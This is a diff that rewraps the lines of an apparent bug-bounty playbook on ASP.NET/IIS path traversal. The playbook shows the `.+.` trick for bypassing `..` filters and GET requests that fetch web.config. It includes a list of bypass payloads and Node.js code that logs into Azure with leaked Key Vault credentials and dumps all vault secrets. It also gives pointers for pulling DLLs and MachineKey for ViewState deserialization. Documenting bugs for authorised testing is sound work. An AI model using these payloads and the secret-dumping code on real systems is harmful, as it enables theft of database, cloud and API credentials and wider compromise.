@@ -2,11 +2,15 @@
 
 ## Overview
 
-ASP.NET download endpoints (`download.aspx?f=filename`) often block `..`. Some IIS configs treat `+` as path separator → `.+.` bypasses `..`-only filters. Successful exploit → `web.config` → Azure Key Vault, Storage keys, AWS keys, DB creds.
+ASP.NET download endpoints (`download.aspx?f=filename`) often block `..`. Some
+IIS configs treat `+` as path separator → `.+.` bypasses `..`-only filters.
+Successful exploit → `web.config` → Azure Key Vault, Storage keys, AWS keys, DB
+creds.
 
 ## Indicators of Vulnerability
 
-- File download endpoint with user-controlled filename param (`f=`, `file=`, `path=`, `name=`, `doc=`)
+- File download endpoint with user-controlled filename param (`f=`, `file=`,
+  `path=`, `name=`, `doc=`)
 - Param plaintext (unencrypted, unhashed)
 - Standard `../` returns HTTP 400 (filter active)
 - ASP.NET on Windows/IIS
@@ -90,7 +94,8 @@ Host: target.example.com
 
 ## Variant 2: Azure Key Vault Credential Escalation
 
-When `web.config` has Key Vault creds, auth to Azure AD + enumerate vault secrets. Escalates file read → full secrets disclosure.
+When `web.config` has Key Vault creds, auth to Azure AD + enumerate vault
+secrets. Escalates file read → full secrets disclosure.
 
 ```javascript
 // npm install azure-keyvault adal-node
@@ -116,7 +121,8 @@ var client = new KeyVault.KeyVaultClient(new KeyVault.KeyVaultCredentials(authen
 client.getSecrets(vaultUri).then(console.log);
 ```
 
-Vault typically contains: FTP creds, DB passwords, API keys, signing certs, service-to-service tokens.
+Vault typically contains: FTP creds, DB passwords, API keys, signing certs,
+service-to-service tokens.
 
 ## Validation
 
@@ -136,7 +142,8 @@ GET /utility/download.aspx?f=.+./.+./web.config HTTP/1.1
 Host: target.example.com
 ```
 
-Confirm valid XML with `<configuration>`, `<appSettings>`, `<connectionStrings>`.
+Confirm valid XML with `<configuration>`, `<appSettings>`,
+`<connectionStrings>`.
 
 **POC — Variant 1:**
 
@@ -180,11 +187,16 @@ Severity: P1
 .././           extra dot insertion
 ```
 
-Note: `.+.` env-specific; not reproduced on every ASP.NET. When fails, iterate full list with Caido Automate.
+Note: `.+.` env-specific; not reproduced on every ASP.NET. When fails, iterate
+full list with Caido Automate.
 
 ## Key Takeaways
 
-- `.+.` exploits IIS/Windows normalization: `+` treated as `/` → `.+.` = `../` while bypassing `..` blacklist.
-- `web.config` = highest-value file — DB creds, MachineKey (ViewState deserialization), cloud SP creds.
-- Code-behind (`.aspx.cs`) compiled into DLLs; not directly readable. Target `/bin/*.dll`, decompile with dnSpy/ILSpy.
-- Azure ASP.NET + Key Vault creds in `web.config` → escalate P2/P3 file read → P1 full secrets disclosure.
+- `.+.` exploits IIS/Windows normalization: `+` treated as `/` → `.+.` = `../`
+  while bypassing `..` blacklist.
+- `web.config` = highest-value file — DB creds, MachineKey (ViewState
+  deserialization), cloud SP creds.
+- Code-behind (`.aspx.cs`) compiled into DLLs; not directly readable. Target
+  `/bin/*.dll`, decompile with dnSpy/ILSpy.
+- Azure ASP.NET + Key Vault creds in `web.config` → escalate P2/P3 file read →
+  P1 full secrets disclosure.
